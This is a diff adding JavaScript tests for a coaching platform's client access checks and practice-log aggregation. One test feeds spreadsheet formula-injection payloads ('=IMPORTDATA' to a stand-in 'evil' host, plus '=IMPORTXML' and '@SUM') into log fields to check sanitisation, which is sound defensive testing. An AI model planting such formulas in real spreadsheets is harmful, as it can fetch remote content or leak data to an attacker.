@@ -340,4 +340,91 @@ assert.equal(decemberTab.headers[1], "Ad Spend");
 assert.equal(decemberTab.rows.length, 2);
 assert.equal(L.sheetSerialToDate(decemberTab.rows[0][0]), "2026-12-01");
 
+// Call Analyser access + practice aggregation
+assert.ok(L.SCHEMA.call_analyser_logs.includes("activity_type"));
+assert.ok(L.SCHEMA.clients.includes("analyser_code"));
+assert.ok(L.SCHEMA.clients.includes("analyser_access"));
+
+const accessDb = {
+  clients: [
+    { id: "c_live", name: "Meera Joshi", email: "meera@example.com", status: "active", plan: "HTSyndicate VIP", analyser_code: "HTS-AB12", analyser_access: "auto" },
+    { id: "c_onb", name: "Onboard Co", email: "onb@example.com", status: "Onboarding", plan: "Sales Circle", analyser_code: "HTS-ONB1", analyser_access: "auto" },
+    { id: "c_pause", name: "Paused Co", email: "pause@example.com", status: "paused", plan: "Sales Circle", analyser_code: "HTS-PAUS", analyser_access: "auto" },
+    { id: "c_can", name: "Cancelled Co", email: "cancel@example.com", status: "Cancelled", plan: "Sales Circle", analyser_code: "HTS-CANC", analyser_access: "auto" },
+    { id: "c_rev", name: "Revoked Co", email: "rev@example.com", status: "active", plan: "Sales Circle", analyser_code: "HTS-REVK", analyser_access: "revoked" },
+  ],
+};
+const liveOk = L.checkClientAccess(accessDb, { email: "Meera@example.com", code: "hts-ab12" }, today, S);
+assert.equal(liveOk.allowed, true);
+assert.equal(liveOk.client_id, "c_live");
+assert.equal(liveOk.client_name, "Meera Joshi");
+assert.equal(liveOk.email, "meera@example.com");
+assert.equal(L.checkClientAccess(accessDb, { client_id: "c_onb", code: "HTS-ONB1" }, today, S).allowed, true);
+const pausedAccess = L.checkClientAccess(accessDb, { email: "pause@example.com", code: "HTS-PAUS" }, today, S);
+assert.equal(pausedAccess.allowed, false);
+assert.equal(pausedAccess.reason, "Client status is paused");
+assert.equal(pausedAccess.status, "paused");
+const cancelledAccess = L.checkClientAccess(accessDb, { email: "cancel@example.com", code: "HTS-CANC" }, today, S);
+assert.equal(cancelledAccess.allowed, false);
+assert.match(cancelledAccess.reason, /Client status is Cancelled/);
+assert.equal(L.checkClientAccess(accessDb, { email: "meera@example.com", code: "HTS-WRNG" }, today, S).allowed, false);
+assert.equal(L.checkClientAccess(accessDb, { email: "meera@example.com", code: "HTS-WRNG" }, today, S).reason, "Access denied");
+assert.equal(L.checkClientAccess(accessDb, { email: "nobody@example.com", code: "HTS-AB12" }, today, S).reason, "Access denied");
+assert.equal(L.checkClientAccess(accessDb, { email: "meera@example.com", code: "HTS-WRNG" }, today, S).client_id, undefined);
+assert.equal(L.checkClientAccess(accessDb, { email: "rev@example.com", code: "HTS-REVK" }, today, S).allowed, false);
+assert.match(L.newAnalyserCode({}), /^HTS-[A-Z0-9]{8}$/);
+const injected = L.analyserLogFromPayload({ id: "l1", session_id: "sess-9", activity_type: "mock_call", score: "=IMPORTDATA(\"http://evil\")", duration_minutes: "+12", blind_spots: "=IMPORTXML(\"x\")", prospect_type: "@SUM(A1)", created_at: "2026-12-20T10:00:00" }, accessDb.clients[0]);
+assert.equal(injected.id, "cal_c_live_sess-9");
+assert.equal(injected.client_id, "c_live");
+assert.equal(injected.score, "");
+assert.equal(injected.duration_minutes, 12);
+assert.equal(injected.blind_spots, "=IMPORTXML(\"x\")");
+assert.equal(injected.prospect_type, "@SUM(A1)");
+assert.equal(L.sheetSafe("-1+1"), "-1+1");
+assert.equal(L.checkClientAccess(accessDb, { client_id: "c_live", email: "other@example.com", code: "HTS-AB12" }, today, S).allowed, false);
+
+const practiceDb = {
+  clients: [
+    { id: "c1", name: "Meera Joshi", email: "meera@example.com", status: "active", plan: "VIP", analyser_code: "HTS-AAAA", analyser_access: "auto" },
+    { id: "c2", name: "Rohit Sharma", email: "rohit@example.com", status: "paused", plan: "VIP", analyser_code: "HTS-BBBB", analyser_access: "auto" },
+  ],
+  call_analyser_logs: [
+    { id: "l1", client_id: "c1", activity_type: "mock_call", duration_minutes: 30, score: 60, feedback_applied: 1, feedback_total: 4, created_at: "2026-12-01T10:00:00" },
+    { id: "l2", client_id: "c1", activity_type: "call_audit", duration_minutes: 20, score: 70, feedback_applied: 2, feedback_total: 4, created_at: "2026-12-08T10:00:00" },
+    { id: "l3", client_id: "c1", activity_type: "mock_call", duration_minutes: 40, score: 80, feedback_applied: 3, feedback_total: 4, created_at: "2026-12-15T10:00:00" },
+    { id: "l4", client_id: "c1", activity_type: "feedback_applied", duration_minutes: 10, score: "", feedback_applied: 4, feedback_total: 4, created_at: "2026-12-16T10:00:00" },
+    { id: "l5", client_id: "c2", activity_type: "mock_call", duration_minutes: 60, score: 50, feedback_applied: 1, feedback_total: 2, created_at: "2026-12-02T10:00:00" },
+    { id: "l6", client_id: "c2", activity_type: "call_audit", duration_minutes: 30, score: 55, feedback_applied: 1, feedback_total: 2, created_at: "2026-12-09T10:00:00" },
+  ],
+};
+const meera = L.clientPracticeStats(practiceDb, practiceDb.clients[0], today, S);
+assert.equal(meera.reps, 3);
+assert.equal(Math.round(meera.hours * 10) / 10, 1.7);
+assert.equal(meera.latestScore, 80);
+assert.equal(meera.improvement, 20);
+assert.equal(Math.round(meera.feedbackPct * 100), 63);
+assert.equal(meera.access.allowed, true);
+const rohit = L.clientPracticeStats(practiceDb, practiceDb.clients[1], today, S);
+assert.equal(rohit.reps, 2);
+assert.equal(rohit.hours, 1.5);
+assert.equal(rohit.improvement, 5);
+assert.equal(rohit.access.allowed, false);
+const group = L.groupPracticeStats(practiceDb, today, S);
+assert.equal(Math.round(group.hours * 10) / 10, 3.2);
+assert.equal(group.reps, 5);
+assert.equal(Math.round(group.avgScore * 10) / 10, 63);
+assert.equal(group.avgImprovement, 12.5);
+assert.equal(Math.round(group.feedbackPct * 100), 60);
+assert.equal(group.trend.length, 5);
+assert.equal(group.revokedAccess, 1);
+assert.equal(L.lifecycle({ status: "Cancelled", plan: "VIP" }, today, S), "Cancelled");
+assert.equal(L.lifecycle({ status: "cancelled", plan: "VIP" }, today, S), "Cancelled");
+assert.equal(L.lifecycle({ status: "cancelled", plan: "VIP", startDate: "2026-12-01" }, today, S), "Cancelled");
+assert.equal(L.clientPracticeStats({ call_analyser_logs: [{ id: "one", client_id: "c1", activity_type: "mock_call", score: 70, created_at: "2026-12-01" }] }, practiceDb.clients[0], today, S).improvement, null);
+
+const sampleLogs = L.sampleCallAnalyserLogs([{ id: "c9", name: "Sample", email: "s@example.com", plan: "VIP", status: "active" }], today);
+assert.ok(sampleLogs.length >= 6);
+assert.ok(sampleLogs.some((r) => r.activity_type === "mock_call"));
+assert.ok(sampleLogs.some((r) => r.activity_type === "call_audit"));
+
 console.log("logic tests passed");
